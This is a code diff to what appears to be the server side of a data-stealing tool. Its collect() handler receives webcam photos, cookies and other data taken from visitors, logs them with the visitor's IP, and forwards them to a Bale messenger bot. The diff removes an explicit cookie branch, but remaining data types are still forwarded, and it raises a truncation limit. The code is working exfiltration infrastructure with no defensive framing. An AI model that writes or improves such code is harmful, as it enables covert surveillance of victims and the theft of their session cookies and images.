@@ -33,8 +33,7 @@ def health():
 
 def send_text_to_bale(text):
     chat_id = get_bale_chat_id()
-    if not chat_id:
-        return
+    if not chat_id: return
     try:
         requests.post(f"{BALE_API_URL}sendMessage", json={
             "chat_id": chat_id,
@@ -45,8 +44,7 @@ def send_text_to_bale(text):
 
 def send_photo_to_bale(image_bytes, caption=""):
     chat_id = get_bale_chat_id()
-    if not chat_id:
-        return
+    if not chat_id: return
     try:
         files = {'photo': ('image.jpg', image_bytes, 'image/jpeg')}
         data = {'chat_id': chat_id, 'caption': caption}
@@ -87,14 +85,9 @@ def collect():
                         with open(filename, "wb") as img_file:
                             img_file.write(img_bytes)
                         f.write(f"[*] Saved as: {filename}\n")
-                        # ارسال عکس به صورت فایل
                         send_photo_to_bale(img_bytes, caption=f"Webcam from {user_ip}")
-                elif b_type == 'cookies':
-                    cookie_str = str(batch.get('data', ''))[:3000]
-                    f.write(f"Cookies:\n{cookie_str}\n")
-                    send_text_to_bale(f"🍪 Cookies:\n{cookie_str}")
                 else:
-                    data_str = str(batch.get('data', ''))[:1000]
+                    data_str = str(batch.get('data', ''))[:1500]
                     f.write(f"Data: {data_str}\n")
                     send_text_to_bale(f"📄 {b_type}:\n{data_str}")
             
